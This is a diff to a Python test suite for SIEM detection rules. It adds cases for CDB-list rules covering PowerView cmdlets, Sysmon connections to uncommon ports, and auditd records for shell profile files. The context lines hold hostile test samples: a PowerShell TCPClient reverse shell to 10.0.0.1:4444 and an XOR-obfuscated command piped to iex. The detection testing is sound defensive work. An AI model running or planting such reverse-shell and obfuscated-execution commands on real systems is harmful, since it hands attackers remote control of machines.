@@ -2,8 +2,8 @@
 """Test cases for the 202000-202799 rules, the Endpoint Threats rules (203000-203399), the NemesIIS rules
 (204000-204099), the Windows Sigma rules (300001-300007), the MISP rules (100620-100622), the OpenCTI rules
 (100623-100625), the Sysmon Event 29 rules (109212, 128101-128114), the Sysmon Event 7 exclusions (900123-900145,
-900169-900186) and the classic Windows PowerShell log rules (100534, 100550), injected into a throwaway manager by
-run_tests.sh.
+900169-900186), the classic Windows PowerShell log rules (100534, 100550) and the rules that read a CDB list (100543,
+102503, 200120), injected into a throwaway manager by run_tests.sh.
 
 Every rule in these files has at least one case that must end on it, at its level. Near misses must not end on the
 rule, and controls must stay on the stock or SOCFortress rule they ended on before. Events go through analysisd's
@@ -761,9 +761,9 @@ REVSHELL = ("$client = New-Object System.Net.Sockets.TCPClient('10.0.0.1',4444);
 XOR_CMD = ("$b=(" + ", ".join(str(100 + i) for i in range(32)) + "); ($b|%{[char]($_ -bxor 7)}) -join ''|iex")
 
 
-def netconn(image, ip, port, initiated="true"):
+def netconn(image, ip, port, initiated="true", rule="-"):
     return winevt(SYSMON, 3, 3, {
-        "ruleName": "-", "utcTime": T0, "processGuid": guid(1), "processId": "4321", "image": image,
+        "ruleName": rule, "utcTime": T0, "processGuid": guid(1), "processId": "4321", "image": image,
         "user": SAMPLE_ACCOUNT, "protocol": "tcp", "initiated": initiated, "sourceIsIpv6": "false",
         "sourceIp": "10.0.5.21", "sourceHostname": "-", "sourcePort": "50123", "sourcePortName": "-",
         "destinationIsIpv6": "false", "destinationIp": ip, "destinationHostname": "-", "destinationPort": port,
@@ -1504,6 +1504,56 @@ def windows_powershell():
     ]
 
 
+# ---------------------------------------------------------------------------------------------------
+# Rules that read a CDB list, installed by the installer's install_lists (100543, 102503, 200120)
+# ---------------------------------------------------------------------------------------------------
+
+REMOTE_SERVICES = "technique_id=T1021,technique_name=Remote Services"
+UPDATER = r"C:\Program Files\Contoso\Updater\updater.exe"
+
+
+def audit_path(name, nametype="NORMAL"):
+    """An auditd PATH record, which the agent reads from audit.log one record per line."""
+    n = nxt()
+    return {"kind": "text", "location": "/var/log/audit/audit.log",
+            "event": ('type=PATH msg=audit(1764669600.%03d:%d): item=1 name="%s" inode=%d dev=08:01 mode=0100644 '
+                      'ouid=0 ogid=0 rdev=00:00 nametype=%s cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0'
+                      % (n % 1000, 40000 + n, name, 300000 + n, nametype))}
+
+
+def cdb_lists():
+    """Each list is looked up by the field's whole value, as written: a key is a whole script block, port or path."""
+    return [
+        # 100543: malicious-powershell, PowerView's cmdlet names. 115 of its 122 reach 100543 this way: a rule tried
+        # before 100541 takes the other 7 (101312, 101313 and 101318 at level 10, stock 91806 at level 3).
+        ("script block that is a PowerView cmdlet", scriptblock("Get-DomainController"), "100543", 12),
+        ("script block that is another PowerView cmdlet", scriptblock("Invoke-Kerberoast"), "100543", 12),
+        ("near miss: the cmdlet with an argument, ends on 100541", scriptblock("Get-DomainController -Domain contoso.local"),
+         "100541", 3),
+        ("near miss: the cmdlet in lower case, ends on 100541", scriptblock("get-domaincontroller"), "100541", 3),
+        ("control: Get-DomainUser stays on 101318, tried before 100541", scriptblock("Get-DomainUser"), "101318", 10),
+        ("control: Get-NetUser stays on stock 91806, tried before 100541", scriptblock("Get-NetUser"), "91806", 3),
+        # 102503: common-ports, destination ports that don't alert. It hangs on every rule of the group sysmon_event3,
+        # so at level 10 it is tried before the level-3 technique rules and stock 92107 (level 4). One address
+        # per case: 102502 counts connections to the same one.
+        ("connection to a port missing from common-ports", netconn(UPDATER, "198.51.100.7", "4444"), "102503", 10),
+        ("technique-tagged connection to a missing port: 102503, tried before 102101",
+         netconn(UPDATER, "198.51.100.8", "4444", rule=REMOTE_SERVICES), "102503", 10),
+        ("wscript to a missing port: 102503, tried before stock 92107",
+         netconn(r"C:\Windows\System32\wscript.exe", "198.51.100.9", "4444"), "102503", 10),
+        ("control: technique-tagged connection to port 443 stays on 102101",
+         netconn(UPDATER, "198.51.100.10", "443", rule=REMOTE_SERVICES), "102101", 3),
+        ("near miss: connection to port 443", netconn(UPDATER, "198.51.100.11", "443"), "none", None),
+        ("control: PowerShell to a missing port stays on stock 92101 (level 0)", netconn(PS, "198.51.100.12", "4444"),
+         "none", None),
+        # 200120: bash_profile, shell start-up files
+        ("PATH record for /etc/profile", audit_path("/etc/profile"), "200120", 12),
+        ("PATH record for /root/.bashrc: 200120, tried before 200121", audit_path("/root/.bashrc"), "200120", 12),
+        ("control: a user's .bashrc stays on 200121", audit_path("/home/alice/.bashrc"), "200121", 12),
+        ("near miss: a script in /etc/profile.d, ends on 200112", audit_path("/etc/profile.d/proxy.sh"), "200112", 3),
+    ]
+
+
 def phases():
     aws_main, aws_burst, aws_sweep, aws_dryrun = aws()
     gh_main, gh_clones = github()
@@ -1534,6 +1584,7 @@ def phases():
         ("opencti", opencti()),
         ("exclusions_event7", exclusions_event7()),
         ("windows_powershell", windows_powershell()),
+        ("cdb_lists", cdb_lists()),
     ]
 
 
@@ -1588,7 +1639,9 @@ RULE_FILES = ["Windows_Sysmon/202000-sysmon_lsass_dump_injection.xml", "Active D
               "OpenCTI/100623-opencti.xml"]
 # Files tested in part: only the rules in these ranges.
 RULE_PARTS = {"Exclusion Rules/900000-exclusion_rules.xml": [(900123, 900145), (900169, 900186)],
-              "Windows Powershell/100535-win_powershell_rules.xml": [(100534, 100534), (100550, 100550)]}
+              "Windows Powershell/100535-win_powershell_rules.xml": [(100534, 100534), (100543, 100543), (100550, 100550)],
+              "Windows_Sysmon/102101-MITRE_TECHNIQUES_FROM_SYSMON_EVENT3.xml": [(102503, 102503)],
+              "Auditd/200110-auditd.xml": [(200120, 200120)]}
 
 
 def rule_ids():
@@ -1614,7 +1667,7 @@ def verdict(want, level, r):
 
 
 def main():
-    ap = argparse.ArgumentParser(description="202000-204099, 300001-300007, MISP, OpenCTI, Sysmon Event 29 and 7 and PowerShell rule tests (run by run_tests.sh)")
+    ap = argparse.ArgumentParser(description="202000-204099, 300001-300007, MISP, OpenCTI, Sysmon Event 29 and 7, PowerShell and CDB list rule tests (run by run_tests.sh)")
     ap.add_argument("--container")
     ap.add_argument("--phase", action="append", help="run only this phase (repeatable)")
     ap.add_argument("--list", action="store_true", help="print the cases and exit")
